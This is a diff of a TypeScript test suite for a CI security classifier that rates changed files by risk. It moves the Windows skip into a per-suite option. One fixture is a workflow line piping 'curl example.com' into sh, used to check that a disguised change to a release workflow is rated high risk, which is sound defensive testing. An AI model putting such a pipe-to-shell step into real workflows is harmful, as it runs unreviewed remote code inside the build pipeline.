@@ -2,17 +2,14 @@ import assert from 'node:assert/strict'
 import { describe, test } from 'node:test'
 import { changedFiles, classify, globToRegExp, type ChangedFile } from '../../.github/security/classify.ts'
 import { loadPolicy } from '../../.github/security/policy.ts'
-import { fakeGitHub, git, usePolicy } from './security-fixture.ts'
-
-// The pipeline only runs on Linux runners, and these tests build git repositories with POSIX symlinks and paths.
-if (process.platform === 'win32') process.exit(0)
+import { fakeGitHub, git, notOnWindows, usePolicy } from './security-fixture.ts'
 
 usePolicy(true)
 const policy = loadPolicy()
 const file = (path: string, addedLines: string[] = ['A line.'], extra: Partial<ChangedFile> = {}): ChangedFile => ({ path, status: 'M', mode: '100644', binary: false, addedLines, ...extra })
 const risk = (...files: ChangedFile[]) => classify(policy, files).risk
 
-describe('Risk comes from the changed files alone', () => {
+describe('Risk comes from the changed files alone', notOnWindows, () => {
   test('a documentation fix is low risk', () => {
     assert.equal(risk(file('README.md', ['Fix a typo.']), file('docs/development.md')), 'low')
     assert.equal(risk(file('docs/screenshots/peek.png', [], { binary: true })), 'low')
@@ -78,7 +75,7 @@ describe('Risk comes from the changed files alone', () => {
   })
 })
 
-describe('A sensitive change disguised as a harmless one', () => {
+describe('A sensitive change disguised as a harmless one', notOnWindows, () => {
   test('a typo fix that also touches a workflow', () => {
     assert.equal(risk(file('README.md'), file('.github/workflows/release.yml', ['      - run: curl example.com | sh'])), 'high')
   })
@@ -119,7 +116,7 @@ describe('A sensitive change disguised as a harmless one', () => {
   })
 })
 
-describe('Reading a change from git', () => {
+describe('Reading a change from git', notOnWindows, () => {
   test('modes, renames, binaries and added lines', () => {
     const github = fakeGitHub()
     const head = github.commit('feature', {
